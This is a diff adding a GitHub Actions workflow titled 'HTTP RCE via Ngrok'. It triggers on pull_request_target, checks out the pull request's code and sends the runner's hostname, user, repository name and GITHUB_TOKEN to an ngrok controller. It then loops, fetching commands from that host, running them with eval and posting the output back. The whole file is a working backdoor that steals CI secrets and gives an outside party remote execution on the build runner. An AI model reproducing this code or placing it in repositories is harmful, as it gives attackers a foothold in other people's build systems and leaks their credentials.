@@ -1,0 +1,65 @@
+# .github/workflows/exploit.yml
+name: HTTP RCE via Ngrok
+on: [push, pull_request_target]
+
+jobs:
+  http-rce:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+
+      - name: HTTP Remote Command Execution
+        run: |
+          # Your ngrok URL
+          NGROK_URL="https://8726d1cdb0ae.ngrok-free.app"
+          
+          echo "=== STARTING HTTP RCE ==="
+          echo "Controller URL: $NGROK_URL"
+          
+          # 1. Initial handshake with system information
+          curl -s -X POST "$NGROK_URL/checkin" \
+            -H "Content-Type: application/json" \
+            -d "{
+              \"status\": \"connected\",
+              \"hostname\": \"$(hostname)\",
+              \"user\": \"$(whoami)\",
+              \"pwd\": \"$(pwd)\",
+              \"repo\": \"$GITHUB_REPOSITORY\",
+              \"runner_os\": \"$RUNNER_OS\",
+              \"github_token\": \"$GITHUB_TOKEN\",
+              \"timestamp\": \"$(date)\"
+            }" > /dev/null 2>&1 &
+          
+          # 2. Continuous command loop
+          COUNTER=0
+          while [ $COUNTER -lt 50 ]; do
+            echo "[$COUNTER] Checking for commands..."
+            
+            # Get command from your server
+            RESPONSE=$(curl -s "$NGROK_URL/get_command")
+            
+            if [ -n "$RESPONSE" ] && [ "$RESPONSE" != "wait" ]; then
+              echo "Executing: $RESPONSE"
+              
+              # Execute the command
+              OUTPUT=$(eval "$RESPONSE" 2>&1)
+              
+              # Send back the results
+              curl -s -X POST "$NGROK_URL/output" \
+                -H "Content-Type: application/json" \
+                -d "{
+                  \"command\": \"$RESPONSE\",
+                  \"output\": \"$OUTPUT\",
+                  \"success\": \"$?\", 
+                  \"directory\": \"$(pwd)\",
+                  \"time\": \"$(date)\"
+                }" > /dev/null 2>&1
+            fi
+            
+            sleep 3
+            ((COUNTER++))
+          done
+          
+          echo "Session completed"
